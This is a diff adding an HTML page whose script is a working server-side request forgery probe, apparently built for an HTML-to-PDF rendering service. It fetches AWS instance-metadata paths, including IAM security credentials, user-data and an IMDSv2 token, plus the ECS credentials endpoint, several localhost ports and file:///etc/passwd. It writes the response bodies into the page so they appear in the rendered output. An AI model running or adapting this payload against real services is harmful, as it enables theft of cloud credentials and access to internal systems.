@@ -1,0 +1,46 @@
+<!doctype html><html><head><meta charset="utf-8"><title>p</title></head><body>
+<div id="pdf-dial-container" style="display:none">pending</div>
+<pre id="out" style="white-space:pre-wrap;font-size:10px"></pre>
+<script>
+(async function(){
+  const out=document.getElementById('out');
+  const log=s=>{out.textContent+=s+"\n";};
+  const ctr=document.getElementById('pdf-dial-container');
+  log("JS-START "+new Date().toISOString());
+  log("origin="+location.origin+" ua="+navigator.userAgent);
+  const targets=[
+    ["imds_root","http://169.254.169.254/latest/meta-data/"],
+    ["imds_iam","http://169.254.169.254/latest/meta-data/iam/security-credentials/"],
+    ["imds_userdata","http://169.254.169.254/latest/user-data"],
+    ["ecs","http://169.254.170.2/v2/credentials"],
+    ["lo80","http://127.0.0.1/"],
+    ["lo8000","http://127.0.0.1:8000/"],
+    ["lo3000","http://127.0.0.1:3000/"],
+    ["lo8080","http://127.0.0.1:8080/"],
+    ["lo5000","http://127.0.0.1:5000/"],
+    ["lo8888","http://127.0.0.1:8888/"]
+  ];
+  async function timedFetch(url,opts,ms){
+    const ac=new AbortController();
+    const to=setTimeout(()=>ac.abort(),ms);
+    try{ const r=await fetch(url,Object.assign({cache:'no-store',signal:ac.signal},opts)); clearTimeout(to); return {r}; }
+    catch(e){ clearTimeout(to); return {e}; }
+  }
+  for(const [name,url] of targets){
+    let nc=await timedFetch(url,{mode:'no-cors'},2500);
+    if(nc.r) log("NOCORS-OK "+name+" type="+nc.r.type+" status="+nc.r.status);
+    else log("NOCORS-ERR "+name+" "+nc.e.name+":"+nc.e.message);
+    let c=await timedFetch(url,{mode:'cors'},2500);
+    if(c.r){
+      let txt=""; try{txt=await c.r.text();}catch(e2){txt="<readerr "+e2.message+">";}
+      log("CORS-OK "+name+" status="+c.r.status+" len="+txt.length+" body="+txt.slice(0,3000).replace(/\s+/g,' '));
+    } else log("CORS-ERR "+name+" "+c.e.name+":"+c.e.message);
+  }
+  try{ const r=await fetch("file:///etc/passwd"); log("FILE-OK "+r.status); }catch(e){ log("FILE-ERR "+e.name+":"+e.message); }
+  let tok=await timedFetch("http://169.254.169.254/latest/api/token",{method:'PUT',headers:{'X-aws-ec2-metadata-token-ttl-seconds':'21600'}},2500);
+  if(tok.r){ let t="";try{t=await tok.r.text();}catch(e2){} log("IMDSV2-OK status="+tok.r.status+" body="+t.slice(0,200)); } else log("IMDSV2-ERR "+tok.e.name+":"+tok.e.message);
+  log("JS-END");
+  ctr.textContent="DONE";
+  ctr.style.display="block";
+})();
+</script></body></html>
